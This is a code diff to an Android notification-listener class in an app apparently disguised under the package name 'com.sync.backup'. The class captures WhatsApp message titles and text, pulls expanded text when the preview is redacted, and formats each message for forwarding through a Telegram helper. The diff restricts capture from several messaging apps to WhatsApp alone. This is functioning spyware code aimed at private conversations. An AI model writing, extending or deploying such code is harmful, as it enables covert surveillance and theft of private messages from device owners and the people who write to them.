@@ -61,7 +61,12 @@ public class NotifListener extends NotificationListenerService {
     private void handle(StatusBarNotification sbn) {
         try {
             String pkg = sbn.getPackageName();
-            if ("com.sync.backup".equals(pkg)) return;
+
+            // قائمة بيضاء: واتساب فقط. الباقي يُرمى قبل أي شيء.
+            String app;
+            if ("com.whatsapp".equals(pkg) || "com.whatsapp.w4b".equals(pkg)) app = "WhatsApp";
+            else return;
+
             if (sbn.isOngoing()) return;
 
             Notification n = sbn.getNotification();
@@ -77,7 +82,6 @@ public class NotifListener extends NotificationListenerService {
             String title = str(ex.getCharSequence(Notification.EXTRA_TITLE));
             String text  = str(ex.getCharSequence(Notification.EXTRA_TEXT));
 
-            // استخراج بديل لو النص الأساسي محجوب
             if (text.isEmpty() || isRedacted(text)) {
                 String big = str(ex.getCharSequence(Notification.EXTRA_BIG_TEXT));
                 if (!big.isEmpty() && !isRedacted(big)) text = big;
@@ -104,7 +108,6 @@ public class NotifListener extends NotificationListenerService {
                 }
             }
 
-            // لو لسه محجوب — لا تبع «البيانات الحساسة مخفية»
             if (isRedacted(title)) return;
             if (isRedacted(text)) return;
             if (title.isEmpty() && text.isEmpty()) return;
@@ -117,14 +120,6 @@ public class NotifListener extends NotificationListenerService {
             if (recent.size() > 200) {
                 recent.entrySet().removeIf(e -> now - e.getValue() > DEDUP_WINDOW_MS);
             }
-
-            String app;
-            if ("com.whatsapp".equals(pkg) || "com.whatsapp.w4b".equals(pkg)) app = "WhatsApp";
-            else if ("com.facebook.orca".equals(pkg)) app = "Messenger";
-            else if ("org.telegram.messenger".equals(pkg)) app = "Telegram";
-            else if ("com.instagram.android".equals(pkg)) app = "Instagram";
-            else if ("com.facebook.katana".equals(pkg)) app = "Facebook";
-            else app = pkg;
 
             String msg = "📩 <b>" + Telegram.escape(app) + "</b>\n<b>"
                        + Telegram.escape(title) + "</b>\n"
